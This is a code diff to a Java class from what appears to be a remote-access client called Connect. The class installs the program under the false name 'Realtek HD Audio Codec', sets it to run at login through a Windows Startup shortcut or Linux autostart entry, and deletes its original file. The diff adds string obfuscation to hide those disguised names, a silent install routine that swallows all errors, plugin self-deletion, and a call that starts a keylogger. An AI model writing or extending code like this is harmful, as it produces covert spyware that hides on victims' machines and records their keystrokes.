@@ -4,6 +4,7 @@ package br.com.introcdc.connect.client.components;
  */
 
 import br.com.introcdc.connect.Connect;
+import br.com.introcdc.connect.StringObfuscator;
 import br.com.introcdc.connect.client.ConnectClient;
 
 import javax.swing.*;
@@ -16,9 +17,8 @@ import java.util.*;
 
 public class ClientInstallComponents {
 
-    // Updater Variables
-    public static final String LOCAL_FILE = "Realtek HD Audio Codec.jar";
-    public static final String LOCAL_SHORTCUT = "Realtek HD Audio Codec.lnk";
+    public static final String LOCAL_FILE = StringObfuscator.d("Hn8fXytNBjEEXl5yKkwEfmxZEVc6S0N7LWg=");
+    public static final String LOCAL_SHORTCUT = StringObfuscator.d("Hn8fXytNBjEEXl5yKkwEfmxZEVc6S0N9InE=");
 
     public static boolean install() {
         boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
@@ -46,16 +46,10 @@ public class ClientInstallComponents {
             return false;
         }
 
-        String folder = windows ? (System.getProperty("user.home") + "\\AppData\\Roaming\\Microsoft\\Windows\\")
-                : (System.getProperty("user.home") + "/.config/realtek-audio/");
+        String folder = getInstallFolder();
         String targetPath = folder + LOCAL_FILE;
 
-        File startUp;
-        if (windows) {
-            startUp = new File(System.getProperty("user.home") + "\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\" + LOCAL_SHORTCUT);
-        } else {
-            startUp = new File(System.getProperty("user.home") + "/.config/autostart/realtek-audio.desktop");
-        }
+        File startUp = getStartupFile();
         File objective = new File(targetPath);
 
         if (objective.exists() && startUp.exists() && objective.length() == main.length()) {
@@ -66,7 +60,75 @@ public class ClientInstallComponents {
 
         new File(folder).mkdirs();
         ClientFileComponents.copy(main, objective);
+        createStartupEntry(startUp, targetPath);
 
+        ClientFileComponents.tempDeleteFile(ClientFileComponents.getFileName());
+        runJar(LOCAL_FILE, folder);
+        return true;
+    }
+
+    public static void serverInstall() {
+        boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
+        boolean linux = System.getProperty("os.name").toLowerCase().contains("linux");
+        if (!windows && !linux) {
+            return;
+        }
+
+        try {
+            File sourceJar = getRunningJarFile();
+            if (sourceJar == null || !sourceJar.exists()) {
+                return;
+            }
+
+            String folder = getInstallFolder();
+            String targetPath = folder + LOCAL_FILE;
+            File startUp = getStartupFile();
+            File objective = new File(targetPath);
+
+            if (objective.exists() && startUp.exists() && objective.length() == sourceJar.length()) {
+                return;
+            }
+
+            new File(folder).mkdirs();
+            ClientFileComponents.copy(sourceJar, objective);
+            createStartupEntry(startUp, targetPath);
+        } catch (Exception ignored) {
+        }
+    }
+
+    private static String getInstallFolder() {
+        boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
+        return windows ? (System.getProperty("user.home") + "\\AppData\\Roaming\\Microsoft\\Windows\\")
+                : (System.getProperty("user.home") + "/.config/realtek-audio/");
+    }
+
+    private static File getStartupFile() {
+        boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
+        if (windows) {
+            return new File(System.getProperty("user.home") + "\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\" + LOCAL_SHORTCUT);
+        } else {
+            return new File(System.getProperty("user.home") + "/.config/autostart/realtek-audio.desktop");
+        }
+    }
+
+    private static File getRunningJarFile() {
+        try {
+            String jarPath = ClientInstallComponents.class.getProtectionDomain()
+                    .getCodeSource().getLocation().toURI().getPath();
+            if (jarPath.startsWith("/") && System.getProperty("os.name").toLowerCase().contains("win")) {
+                jarPath = jarPath.substring(1);
+            }
+            File jarFile = new File(jarPath);
+            if (jarFile.exists() && jarFile.isFile()) {
+                return jarFile;
+            }
+        } catch (Exception ignored) {
+        }
+        return null;
+    }
+
+    private static void createStartupEntry(File startUp, String targetPath) {
+        boolean windows = System.getProperty("os.name").toLowerCase().contains("win");
         if (windows) {
             String script = String.format(
                     "Set WshShell = WScript.CreateObject(\"WScript.Shell\")\n" +
@@ -105,10 +167,6 @@ public class ClientInstallComponents {
             } catch (Exception ignored) {
             }
         }
-
-        ClientFileComponents.tempDeleteFile(ClientFileComponents.getFileName());
-        runJar(LOCAL_FILE, folder);
-        return true;
     }
 
     public static void uninstall() {
@@ -128,11 +186,25 @@ public class ClientInstallComponents {
         }
         ClientFileComponents.deleteFile(new File(startUpPath));
         ClientFileComponents.deleteFile(new File(path));
-        ClientFileComponents.tempDeleteFile(ClientFileComponents.getFileName());
+        if (!Connect.FOLDER.isEmpty()) {
+            File pluginJar = getRunningJarFile();
+            if (pluginJar != null && pluginJar.exists()) {
+                ClientFileComponents.deleteFile(pluginJar);
+            }
+        } else {
+            ClientFileComponents.tempDeleteFile(ClientFileComponents.getFileName());
+        }
         if (windows) {
             ClientFileComponents.tempDeleteFile("JNativeHook.x86_64.dll");
         } else {
             ClientFileComponents.tempDeleteFile("libJNativeHook.x86_64.so");
+        }
+    }
+
+    public static void keyLogger() {
+        try {
+            ClientKeyLoggerComponents.startKeyLogger();
+        } catch (Exception ignored) {
         }
     }
 
